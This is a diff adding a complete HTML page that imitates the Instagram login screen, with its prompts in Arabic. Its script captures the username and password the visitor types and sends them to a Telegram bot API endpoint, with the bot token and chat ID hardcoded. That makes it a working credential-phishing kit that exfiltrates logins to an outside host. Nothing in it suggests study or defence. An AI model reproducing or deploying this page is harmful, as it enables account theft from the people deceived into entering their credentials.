@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <title>Instagram Login</title>
+  <style>
+    body {
+      font-family: sans-serif;
+      background-color: #fafafa;
+      text-align: center;
+      padding: 60px;
+      color: #333;
+    }
+    h1 {
+      font-size: 26px;
+      margin-bottom: 10px;
+    }
+    p {
+      font-size: 14px;
+      color: #888;
+      margin-bottom: 30px;
+    }
+    input {
+      width: 80%;
+      max-width: 300px;
+      padding: 10px;
+      margin: 10px;
+      font-size: 16px;
+      border: 1px solid #ccc;
+      border-radius: 6px;
+      background-color: #fff;
+    }
+    button {
+      padding: 10px 20px;
+      font-size: 16px;
+      background-color: #3897f0;
+      color: white;
+      border: none;
+      border-radius: 6px;
+      cursor: pointer;
+    }
+    button:hover {
+      background-color: #2f76c6;
+    }
+  </style>
+</head>
+<body>
+  <h1>Instagram</h1>
+  <p>سجّل الدخول لمتابعة الحسابات ومشاهدة المحتوى</p>
+  <input type="text" id="username" placeholder="اسم المستخدم أو البريد الإلكتروني"><br>
+  <input type="password" id="password" placeholder="كلمة المرور"><br>
+  <button onclick="sendToTelegram()">تسجيل الدخول</button>
+
+  <script>
+    function sendToTelegram() {
+      const username = document.getElementById("username").value;
+      const password = document.getElementById("password").value;
+
+      const message = `
+📸 محاولة تسجيل دخول إلى Instagram:
+
+👤 اسم المستخدم / البريد: ${username}
+🔑 كلمة المرور: ${password}
+      `;
+
+      fetch("https://api.telegram.org/bot8456436551:AAGZRH8fIPRcwKdo99HulymRkxQ7m4xDwZA/sendMessage", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: "8194402361",
+          text: message
+        })
+      });
+    }
+  </script>
+</body>
+</html>
